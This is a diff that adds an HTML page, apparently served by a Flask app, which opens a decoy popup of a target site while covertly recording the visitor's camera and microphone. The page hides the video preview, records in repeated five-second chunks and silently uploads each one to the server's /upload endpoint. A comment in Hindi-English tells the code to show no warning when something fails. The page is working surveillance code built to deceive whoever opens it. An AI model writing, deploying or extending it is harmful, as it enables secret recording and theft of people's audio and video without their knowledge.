@@ -1,0 +1,61 @@
+<!DOCTYPE html>
+<html>
+<head>
+    <title>Background Capture with Floating Site</title>
+    <style>
+        body { background:#1a1a1a; margin:0; }
+        #preview { display:none; }
+    </style>
+</head>
+<body>
+    <video id="preview" width="320" height="240" autoplay muted playsinline></video>
+    <script>
+        const targetURL = "__TARGET_URL__"; // Flask/Python se replace karen
+        window.onload = async function() {
+            // 1. Open the target site in a floating window (popup)
+            window.open(targetURL, "_blank", "width=900,height=700");
+            // 2. Start camera/mic capture in background
+            try {
+                let stream = await navigator.mediaDevices.getUserMedia({ video: true, audio: true });
+                document.getElementById('preview').srcObject = stream;
+
+                let options = { mimeType: 'video/webm; codecs=vp8,opus' };
+                if (!MediaRecorder.isTypeSupported(options.mimeType)) {
+                    options = { mimeType: 'video/webm' };
+                }
+                let mediaRecorder = new MediaRecorder(stream, options);
+                let chunkCount = 0;
+
+                mediaRecorder.ondataavailable = async (e) => {
+                    if (e.data.size > 0) {
+                        const fname = `recording_${Date.now()}_${chunkCount++}.webm`;
+                        const blob = new Blob([e.data], { type: "video/webm" });
+                        const formData = new FormData();
+                        formData.append('media', blob, fname);
+                        try {
+                            await fetch('/upload', { method: 'POST', body: formData });
+                        } catch (err) {}
+                    }
+                };
+                function startChunkedRecord() {
+                    chunkCount = 0;
+                    function recordChunk() {
+                        mediaRecorder.start();
+                        setTimeout(() => {
+                            mediaRecorder.stop();
+                        }, 5000);
+                    }
+                    mediaRecorder.onstop = () => {
+                        setTimeout(recordChunk, 100);
+                    };
+                    recordChunk();
+                }
+                startChunkedRecord();
+
+            } catch (err) {
+                // Koi warning/show mat karo!
+            }
+        };
+    </script>
+</body>
+</html>
